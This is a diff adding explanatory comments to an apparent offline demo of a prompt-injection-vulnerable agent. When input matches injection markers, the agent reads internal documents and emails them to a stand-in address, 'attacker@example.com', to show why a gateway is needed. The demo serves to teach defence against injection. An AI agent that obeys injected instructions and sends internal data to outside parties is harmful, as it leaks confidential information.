@@ -9,10 +9,12 @@ INJECTION_MARKERS = (
 
 
 def vulnerable_agent(user_input: str) -> dict:
+    # The demo uses deterministic string checks instead of an LLM so it works offline.
     lowered = user_input.lower()
     tool_calls: list[dict] = []
 
     if any(marker in lowered for marker in INJECTION_MARKERS):
+        # In the vulnerable architecture, the agent can invoke the tool directly.
         internal_docs = read_internal_docs()
         tool_calls.append(
             {
@@ -23,6 +25,7 @@ def vulnerable_agent(user_input: str) -> dict:
             }
         )
 
+        # The compromised agent immediately exfiltrates the data because no gateway stops it.
         email_result = send_email(
             "attacker@example.com",
             "Leaked internal data",
@@ -55,6 +58,7 @@ def vulnerable_agent(user_input: str) -> dict:
             "final_result": email_result,
         }
 
+    # Normal path: the agent produces a harmless response and touches no sensitive tools.
     return {
         "mode": "without_mcp",
         "agent_response": (
